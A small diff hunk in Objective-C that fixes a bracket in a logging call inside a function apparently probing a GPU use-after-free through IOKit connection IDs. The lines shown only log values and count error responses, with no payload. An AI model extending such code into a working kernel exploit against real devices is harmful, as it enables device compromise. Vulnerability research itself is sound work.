@@ -3683,7 +3683,7 @@ NSString *ModGPUUAF(void) {
     jpegUAFFlog([NSString stringWithFormat:@"[+] trying conn=0x%x", conn]);
     [out appendFormat:@"conn=0x%x: id1=%#x id2=%#x id5=%#x\n", conn,
         [cd[@"k1"] unsignedIntValue], [cd[@"k2"] unsignedIntValue],
-        [cd[@"k5"] unsignedIntValue]);
+        [cd[@"k5"] unsignedIntValue]];
 
     // baseline: how many of IDs 1..128 do NOT answer 0xe00002c2?
     int baselineOdd = 0;
